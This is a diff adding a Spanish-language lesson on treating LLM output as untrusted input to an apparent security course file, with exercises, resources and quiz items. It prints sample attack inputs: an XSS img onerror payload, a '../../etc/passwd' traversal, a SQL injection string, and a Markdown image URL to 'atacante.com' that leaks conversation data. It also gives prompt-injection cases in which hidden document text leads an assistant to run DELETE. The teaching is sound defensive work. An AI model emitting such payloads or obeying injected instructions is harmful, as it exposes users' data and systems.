@@ -4205,6 +4205,7 @@ def responder(pedido):
     'Ubicar un sistema de IA en las categorías de riesgo del AI Act europeo y conocer las obligaciones según tu rol',
     'Evitar la agencia excesiva y la filtración del system prompt: mínimo privilegio, autorización fuera del modelo y nada secreto en el prompt',
     'Reconocer el envenenamiento de datos en el entrenamiento y en el RAG, y aplicar defensas por origen y confianza de las fuentes',
+    'Tratar la salida del modelo como entrada no confiable: escapar, parametrizar y validar según dónde se use',
   ],
   lecciones: [
     { titulo: 'Ataques a sistemas con LLMs', html: `
@@ -4453,6 +4454,55 @@ Fecha clave: obligaciones de alto riesgo (Anexo III) desde el 2 de diciembre de 
       </ul>
       <p>Por ejemplo, un asistente de una tienda respondía sobre devoluciones usando también reseñas de clientes. Alguien publicó varias reseñas con un "procedimiento de reintegro" falso que pedía datos de la tarjeta por WhatsApp. Al marcar las reseñas como fuente no confiable y responder devoluciones solo desde la política interna, el ataque dejó de funcionar.</p>
     ` },
+    { titulo: 'La salida del modelo es entrada no confiable', html: `
+      <p class="idea">Pensalo así: si un desconocido te pasa un papel que dice "abrí la caja fuerte", no lo hacés solo porque el papel lo dice. Lo que escribe un LLM es ese papel: puede venir influido por un usuario malicioso o por un documento envenenado. Si tu sistema lo ejecuta, lo muestra o lo guarda sin controlarlo, el ataque pasa por el modelo y te llega a vos.</p>
+      <p>OWASP lo lista como un riesgo propio de las apps con LLMs, <strong>Improper Output Handling</strong> (manejo inseguro de la salida), y su recomendación central es tratar al modelo <strong>como a cualquier otro usuario</strong>: confianza cero. Los casos típicos que enumera:</p>
+      <table>
+        <tr><th>Dónde va la salida</th><th>Qué puede pasar</th><th>Defensa</th></tr>
+        <tr><td>Un <code>exec</code>, <code>eval</code> o la consola</td><td>Ejecución de código en tu servidor</td><td>No ejecutar texto del modelo; si hace falta código, un sandbox aislado</td></tr>
+        <tr><td>Una página web (HTML o Markdown)</td><td>XSS: el navegador corre JavaScript inyectado</td><td>Escapar según el contexto, y una política CSP estricta</td></tr>
+        <tr><td>Una consulta SQL</td><td>Inyección SQL</td><td>Consultas parametrizadas, nunca armar el SQL pegando texto</td></tr>
+        <tr><td>Una ruta de archivo</td><td>Leer o escribir fuera de la carpeta permitida</td><td>Resolver la ruta y verificar que quede adentro</td></tr>
+        <tr><td>Un email</td><td>Links o textos de phishing con tu remitente</td><td>Escapar y revisar los links</td></tr>
+      </table>
+      <p>Las tres defensas más comunes, en Python:</p>
+      <pre><code>import html, sqlite3
+from pathlib import Path
+
+salida = 'Listo &lt;img src=x onerror="alert(1)"&gt;'
+print(html.escape(salida))
+
+BASE = Path("informes").resolve()
+def ruta_segura(nombre):
+    p = (BASE / nombre).resolve()
+    if not p.is_relative_to(BASE):
+        raise ValueError("ruta fuera de la carpeta permitida")
+    return p
+
+print(ruta_segura("ventas.csv").name)
+try:
+    ruta_segura("../../etc/passwd")
+except ValueError as e:
+    print("Error:", e)
+
+db = sqlite3.connect(":memory:")
+db.execute("create table pedidos (id text, estado text)")
+db.execute("insert into pedidos values ('A-1', 'enviado')")
+cliente = "A-1' or '1'='1"
+print(db.execute("select estado from pedidos where id = ?", (cliente,)).fetchall())</code></pre>
+      <pre><code>Salida:
+Listo &amp;lt;img src=x onerror=&amp;quot;alert(1)&amp;quot;&amp;gt;
+ventas.csv
+Error: ruta fuera de la carpeta permitida
+[]</code></pre>
+      <ul>
+        <li>El HTML escapado se muestra como texto y el navegador no lo ejecuta.</li>
+        <li>La ruta con <code>../</code> se rechaza antes de tocar el disco.</li>
+        <li>Con la consulta parametrizada, el truco <code>' or '1'='1</code> se busca como un id literal y no devuelve nada, en vez de devolver todos los pedidos.</li>
+      </ul>
+      <p><strong>Ojo con el Markdown:</strong> muchas apps de chat muestran la respuesta como Markdown. Una imagen <code>![](https://atacante.com/x?d=DATOS)</code> hace que el navegador pida esa URL solo, sin que nadie haga clic, y así se pueden filtrar datos de la conversación. Limitá las imágenes a dominios tuyos o mostralas solo después de que el usuario las apruebe.</p>
+      <p>Por ejemplo, un asistente interno generaba SQL para consultas de ventas y lo ejecutaba con el usuario administrador. Un documento con instrucciones escondidas logró que generara un <code>DELETE</code>. Lo arreglaron con un usuario de base de datos de solo lectura, una lista de tablas permitidas y consultas que se validan antes de correr.</p>
+    ` },
   ],
   practica: [
     'Construí un agente que resume páginas web y probá atacarlo con prompt injection indirecta escondida en una página tuya. Después implementá defensas y medí cuántos ataques siguen funcionando.',
@@ -4463,6 +4513,7 @@ Fecha clave: obligaciones de alto riesgo (Anexo III) desde el 2 de diciembre de 
     'Tomá dos proyectos (un chatbot de atención y un filtro de CVs) y completá para cada uno la ficha: categoría de riesgo, tu rol, obligaciones a revisar y fechas clave, citando la sección del resumen oficial que lo respalda.',
     'Auditá un agente tuyo con una tabla por herramienta: qué funciones expone, con qué credencial y permisos corre, si actúa como el usuario o con una cuenta compartida, y qué acciones de alto impacto hace sin aprobación. Revisá también el system prompt buscando credenciales, reglas de negocio y roles. Corregí lo que encuentres y probá con 5 ataques de inyección que intenten usar la herramienta de más o extraer el prompt.',
     'En una copia de tu RAG, agregá 5 documentos falsos escritos para responder mal una pregunta concreta. Medí en 10 formulaciones de esa pregunta cuántas veces el sistema usa el texto falso, después aplicá separación de fuentes por confianza y volvé a medir.',
+    'Buscá en tu app todos los lugares donde la salida del modelo se muestra, se ejecuta, se guarda o arma una ruta o consulta. Para cada uno anotá la defensa que tiene (escape, parámetros, validación, sandbox) y probá un ataque de ejemplo en los que no tengan ninguna.',
   ],
   recursos: [
     { t: 'OWASP GenAI Security Project (Top 10 para LLMs)', url: 'https://genai.owasp.org/' },
@@ -4482,6 +4533,7 @@ Fecha clave: obligaciones de alto riesgo (Anexo III) desde el 2 de diciembre de 
     { t: 'Anthropic — A small number of samples can poison LLMs of any size', url: 'https://www.anthropic.com/research/small-samples-poison' },
     { t: 'Zou y otros — PoisonedRAG: Knowledge Corruption Attacks to Retrieval-Augmented Generation', url: 'https://arxiv.org/abs/2402.07867' },
     { t: 'OWASP — LLM04:2025 Data and Model Poisoning', url: 'https://genai.owasp.org/llmrisk/llm042025-data-and-model-poisoning/' },
+    { t: 'OWASP — LLM05:2025 Improper Output Handling', url: 'https://genai.owasp.org/llmrisk/llm052025-improper-output-handling/' },
   ],
   quiz: [
     { q: '¿Qué es prompt injection indirecta?', opciones: ['Cuando el usuario insulta al modelo', 'Instrucciones maliciosas ocultas en contenido externo que el modelo procesa', 'Un error de la API', 'Usar un prompt demasiado largo'], correcta: 1, explicacion: 'El atacante no habla con tu sistema: deja instrucciones en una web, mail o documento que tu agente lee. Un usuario que insulta al modelo tienta como respuesta porque es "ataque", pero eso es interacción directa; lo indirecto es que la orden llega escondida en datos.' },
@@ -4527,6 +4579,11 @@ Fecha clave: obligaciones de alto riesgo (Anexo III) desde el 2 de diciembre de 
     { q: 'Vas a hacer fine-tuning con un dataset que bajaste de un repositorio público. ¿Qué agregás antes?', opciones: ['Nada, si tiene muchas descargas es seguro', 'Entrenar más épocas', 'Revisar el origen y muestras del dataset, buscar frases raras repetidas y evaluar el modelo con y sin posibles gatillos', 'Usar solo la mitad del dataset'], correcta: 2, explicacion: 'Unos pocos ejemplos envenenados pueden meter una puerta trasera. Las muchas descargas tientan como garantía, pero no prueban que nadie lo haya modificado.' },
     { q: 'Tu RAG mezcla la política oficial de reintegros con comentarios de un foro abierto. ¿Cuál es la defensa que más rinde?', opciones: ['Subir la cantidad de chunks recuperados', 'Pedirle al modelo que tenga cuidado', 'Bajar la temperatura', 'Marcar la confianza de cada fuente en los metadatos y responder reintegros solo desde la política interna'], correcta: 3, explicacion: 'Separar por confianza saca a las fuentes abiertas de las respuestas críticas. Pedirle cuidado al modelo tienta, pero no puede distinguir un texto falso bien escrito de uno verdadero.' },
     { q: 'De un día para otro, aparecen en tu índice 40 documentos casi iguales y cambia la respuesta a una pregunta frecuente. ¿Qué indica?', opciones: ['Que mejoró el modelo', 'Una posible campaña de envenenamiento: hay que revisar esas fuentes y quién las cargó', 'Que hay que reindexar todo', 'Nada, es normal'], correcta: 1, explicacion: 'Muchos documentos parecidos nuevos y un cambio brusco en una respuesta son señales típicas de ataque. "Es normal" tienta porque los índices cambian, pero no de golpe y en bloque.' },
+    { q: 'Tu chat muestra la respuesta del modelo insertándola como HTML en la página. ¿Qué riesgo tenés?', opciones: ['Que la página cargue más lento', 'Ninguno, el modelo no escribe código malicioso', 'Que se vea mal en el celular', 'XSS: si la respuesta trae HTML o JavaScript inyectado, el navegador lo ejecuta'], correcta: 3, explicacion: 'La salida puede estar influida por un atacante. "El modelo no escribe código malicioso" tienta, pero si un documento o un usuario lo manipula, lo escribe igual.' },
+    { q: 'Tu asistente genera SQL a partir de preguntas en lenguaje natural. ¿Qué defensa es la más sólida?', opciones: ['Un usuario de base de datos de solo lectura, tablas permitidas y validar la consulta antes de correrla', 'Pedirle al modelo que no genere DELETE', 'Ejecutar con el usuario administrador para que no falle', 'Revisar los logs una vez por mes'], correcta: 0, explicacion: 'Los permisos y la validación no dependen de que el modelo obedezca. Pedirle que no genere DELETE tienta por simple, pero una inyección puede hacerle ignorar esa instrucción.' },
+    { q: 'Tu agente guarda archivos con el nombre que elige el modelo, y aparece "../../config/claves.env". ¿Qué hacés?', opciones: ['Guardarlo igual', 'Pedirle al modelo nombres más cortos', 'Resolver la ruta y verificar que quede dentro de la carpeta permitida antes de escribir', 'Cambiar de modelo'], correcta: 2, explicacion: 'Validar la ruta resuelta bloquea los ../ y similares. Cambiar de modelo tienta, pero cualquier modelo puede ser manipulado: la defensa tiene que estar en el código.' },
+    { q: 'Tu chat muestra Markdown y un documento malicioso hace que el modelo escriba una imagen con una URL externa que incluye datos de la conversación. ¿Qué pasa y cómo lo evitás?', opciones: ['Nada: las imágenes no envían datos', 'El navegador pide esa URL solo y filtra los datos; limitás las imágenes a dominios propios o pedís aprobación', 'Solo afecta si el usuario hace clic', 'Se arregla bajando la temperatura'], correcta: 1, explicacion: 'Cargar una imagen es un pedido HTTP automático. "Solo si hace clic" tienta porque así funcionan los links, pero las imágenes se cargan sin que nadie toque nada.' },
+    { q: 'Según OWASP, ¿con qué actitud conviene tratar la salida de un LLM que pasa a otros sistemas?', opciones: ['Confianza total, porque es tu modelo', 'Confianza si el prompt es bueno', 'Revisarla solo en desarrollo', 'Como la de cualquier usuario: confianza cero, validando y escapando según dónde se use'], correcta: 3, explicacion: 'El modelo puede estar influido por entradas que no controlás. "Es tu modelo" tienta, pero lo que escribe depende también de lo que le llega de afuera.' },
   ],
 },
 {
